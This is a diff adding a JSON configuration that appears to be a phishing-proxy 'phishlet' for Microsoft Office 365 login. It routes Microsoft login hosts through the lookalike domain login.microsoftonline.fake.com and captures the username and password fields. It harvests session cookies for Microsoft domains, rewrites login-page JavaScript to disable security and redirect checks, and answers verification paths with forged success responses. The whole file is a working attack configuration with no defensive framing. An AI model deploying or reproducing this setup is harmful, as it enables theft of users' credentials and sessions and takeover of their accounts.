@@ -1,0 +1,270 @@
+{
+  "name": "Microsoft Office 365 Login",
+  "author": "@your_alias",
+  "min_version": "1.0.0",
+  "target_url": "https://outlook.office.com/mail/",
+  "redirect_url": "https://outlook.office.com/mail/",
+  "proxy_domain": "login.microsoftonline.fake.com",
+  "proxy_auth": "/login",
+  "puppet_enabled": true,
+  "puppet_config": {
+    "name": "Microsoft",
+    "host": "https://login.microsoftonline.com",
+    "extract_path": "/common/login",
+    "request_match": "^/common/SAS/ProcessAuth.*$",
+    "response_trigger": "/landingv2"
+  },
+  
+  "hosts_to_proxy": [
+    {
+      "host": "login.live.com",
+      "orignal_subdomain": "login",
+      "proxy_subdomain": "login",
+      "reverse_filter": true,
+      "auto_filter": true,
+      "session": true,
+      "is_landing": true
+    },
+    {
+      "host": "fpt.live.com",
+      "orignal_subdomain": "fpt",
+      "proxy_subdomain": "fpt",
+      "reverse_filter": true,
+      "auto_filter": true,
+      "session": true
+    },
+    {
+      "host": "fpt.microsoft.com",
+      "orignal_subdomain": "fpt",
+      "proxy_subdomain": "fpt1",
+      "reverse_filter": true,
+      "auto_filter": true,
+      "session": true
+    },
+    {
+      "host": "login.microsoft.com",
+      "orignal_subdomain": "login",
+      "proxy_subdomain": "logon",
+      "reverse_filter": true,
+      "auto_filter": true,
+      "session": true
+    },
+    {
+      "host": "login.microsoftonline.com",
+      "orignal_subdomain": "login",
+      "proxy_subdomain": "logon2",
+      "reverse_filter": true,
+      "auto_filter": true,
+      "session": true
+    },
+    {
+      "host": "www.office.com",
+      "orignal_subdomain": "www",
+      "proxy_subdomain": "www",
+      "reverse_filter": true,
+      "auto_filter": true,
+      "session": true
+    },
+    {
+      "host": "msauth.net",
+      "orignal_subdomain": "*",
+      "proxy_subdomain": "msauth",
+      "reverse_filter": true,
+      "auto_filter": true,
+      "session": true
+    },
+    {
+      "host": "account.microsoft.com",
+      "orignal_subdomain": "account",
+      "proxy_subdomain": "account",
+      "reverse_filter": true,
+      "auto_filter": true,
+      "session": true
+    },
+    {
+      "host": "browser.events.data.microsoft.com",
+      "orignal_subdomain": "browser",
+      "proxy_subdomain": "browser",
+      "reverse_filter": true,
+      "auto_filter": true,
+      "session": true
+    }
+  ],
+  
+  "filters": [
+    {
+      "type": "javascript",
+      "url": "login.live.com",
+      "method": "*",
+      "locate": "function\\s+(getRedirect|getSecurity|getAuth|getCheck|getVerify)",
+      "replace": "// SECURITY DISABLED: function $& {}"
+    },
+    {
+      "type": "javascript",
+      "url": "login.live.com",
+      "method": "*",
+      "locate": "(top|parent|window|location)\\.href\\s*=\\s*[\"']?([^\"']*microsoft[^\"']*)[\"']?",
+      "replace": "console.log(\"🚫 REDIRECT BLOCKED:\", $2);"
+    },
+    {
+      "type": "regex",
+      "url": "login.live.com",
+      "method": "*",
+      "locate": "\\/s\\/[a-f0-9]{40,64}",
+      "replace": "/blocked-security-check"
+    },
+    {
+      "type": "javascript",
+      "url": "login.live.com",
+      "method": "*",
+      "locate": "top\\.location\\.href\\s*=\\s*data\\.redirect_url;?",
+      "replace": "top.location.href = \"/landingv2\";"
+    },
+    {
+      "type": "javascript",
+      "url": "login.microsoft.com",
+      "method": "*",
+      "locate": "top\\.location\\.href\\s*=\\s*data\\.redirect_url;?",
+      "replace": "top.location.href = \"/landingv2\";"
+    },
+    {
+      "type": "javascript",
+      "url": "login.microsoftonline.com",
+      "method": "*",
+      "locate": "top\\.location\\.href\\s*=\\s*data\\.redirect_url;?",
+      "replace": "top.location.href = \"/landingv2\";"
+    },
+    {
+      "type": "javascript",
+      "url": "www.office.com",
+      "method": "*",
+      "locate": "top\\.location\\.href\\s*=\\s*data\\.redirect_url;?",
+      "replace": "top.location.href = \"/landingv2\";"
+    },
+    {
+      "type": "javascript",
+      "url": "account.microsoft.com",
+      "method": "*",
+      "locate": "top\\.location\\.href\\s*=\\s*data\\.redirect_url;?",
+      "replace": "top.location.href = \"/landingv2\";"
+    }
+  ],
+  
+  "auth_urls": [
+    "/landingv2"
+  ],
+  
+  "credentials": [
+    {
+      "type": "post",
+      "name": "username",
+      "keyword": "login",
+      "regexp": "false"
+    },
+    {
+      "type": "post",
+      "name": "password", 
+      "keyword": "passwd",
+      "regexp": "false"
+    }
+  ],
+  
+  "cookies": [
+    ".live.com:*",
+    "live.com:*", 
+    ".microsoft.com:*",
+    "microsoft.com:*",
+    ".microsoftonline.com:*",
+    "microsoftonline.com:*"
+  ],
+  
+  "intercept_responses": [
+    {
+      "domain": "login.live.com",
+      "path": "^/s/[a-f0-9]{64}",
+      "status": 200,
+      "body": "{\"redirect_url\": \"/landingv2\", \"success\": true}",
+      "mime": "application/json"
+    },
+    {
+      "domain": "live.com",
+      "path": "^/s/[a-f0-9]{64}",
+      "status": 200,
+      "body": "{\"redirect_url\": \"/landingv2\", \"success\": true}",
+      "mime": "application/json"
+    },
+    {
+      "domain": "microsoft.com",
+      "path": "^/s/[a-f0-9]{64}",
+      "status": 200,
+      "body": "{\"redirect_url\": \"/landingv2\", \"success\": true}",
+      "mime": "application/json"
+    },
+    {
+      "domain": "microsoftonline.com",
+      "path": "^/s/[a-f0-9]{64}",
+      "status": 200,
+      "body": "{\"redirect_url\": \"/landingv2\", \"success\": true}",
+      "mime": "application/json"
+    },
+    {
+      "domain": "office.com",
+      "path": "^/s/[a-f0-9]{64}",
+      "status": 200,
+      "body": "{\"success\": true}",
+      "mime": "application/json"
+    },
+    {
+      "domain": ".*",
+      "path": ".*(/s/|check|verify|auth|security).*",
+      "status": 200,
+      "body": "{\"success\": true, \"valid\": true, \"authenticated\": true}",
+      "mime": "application/json"
+    },
+    {
+      "domain": "browser.events.data.microsoft.com",
+      "path": ".*",
+      "status": 200,
+      "body": "",
+      "mime": "text/plain"
+    }
+  ],
+  
+  "force_post": [
+    {
+      "url": "/common/SAS/ProcessAuth",
+      "method": "POST",
+      "keyword": "ctx",
+      "regexp": "false",
+      "replace_value": "puppet_handled"
+    }
+  ],
+  
+  "force_get": [
+    {
+      "url": "/common/SAS/ProcessAuth",
+      "method": "GET",
+      "keyword": "code",
+      "regexp": "false",
+      "replace_value": "puppet_handled"
+    }
+  ],
+  
+  "inject_js": [
+    {
+      "host": "login.microsoftonline.com",
+      "url": "/common/login",
+      "js_code": "console.log('Microsoft login page loaded via EvilPunch');"
+    }
+  ],
+  
+  "landing_url": "/",
+  "landing_host": "login.microsoftonline.fake.com",
+  "redirect_on_host": "login.microsoftonline.fake.com",
+  "redirect_on_url": "/landingv2",
+  "redirect_on_param": {
+    "param": "state",
+    "value": "redirect_complete"
+  },
+  "after_login_url": "https://outlook.office.com/mail/"
+}
